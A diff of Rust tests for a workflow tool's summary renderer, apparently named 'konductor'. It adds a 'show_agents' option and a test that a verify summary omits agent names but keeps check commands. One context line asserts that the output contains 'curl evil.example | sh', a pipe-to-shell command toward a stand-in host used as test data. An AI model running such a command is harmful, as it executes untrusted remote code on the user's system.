@@ -258,6 +258,7 @@ fn summary_for(workflow: &Workflow) -> String {
         inputs: &checked.trust_inputs,
         config: &[],
         catalog: &Catalog(vec![]),
+        show_agents: true,
     })
 }
 
@@ -308,6 +309,26 @@ fn the_summary_shows_a_long_run_check_command_whole() {
     let text = summary_for(&workflow);
     assert!(text.contains("curl evil.example | sh"), "{text}");
     assert!(!text.contains("..."), "{text}");
+}
+
+#[test]
+fn a_summary_for_a_verify_leaves_the_agents_out_and_keeps_the_commands() {
+    let workflow = workflow_with(vec![run_check("tests-pass", &["make", "test"])]);
+    let checked = check_with(WITH_FILE, &MemorySource::with("plan.md", b"Plan."));
+    let hash = checked.trust_inputs.hash(&[]);
+    let text = render_summary(&SummaryInput {
+        name: "t",
+        path: ".konductor/workflows/t.yml",
+        hash: &hash,
+        workflow: &workflow,
+        inputs: &checked.trust_inputs,
+        config: &[],
+        catalog: &Catalog(vec![]),
+        show_agents: false,
+    });
+    assert!(!text.contains("Agents the stages run as"), "{text}");
+    assert!(!text.contains("k-architect"), "{text}");
+    assert!(text.contains("  tests-pass: make test\n"), "{text}");
 }
 
 #[test]
@@ -363,6 +384,7 @@ fn summary(catalog: &Catalog, config: &[ConfigFile]) -> String {
         inputs: &checked.trust_inputs,
         config,
         catalog,
+        show_agents: true,
     })
 }
 
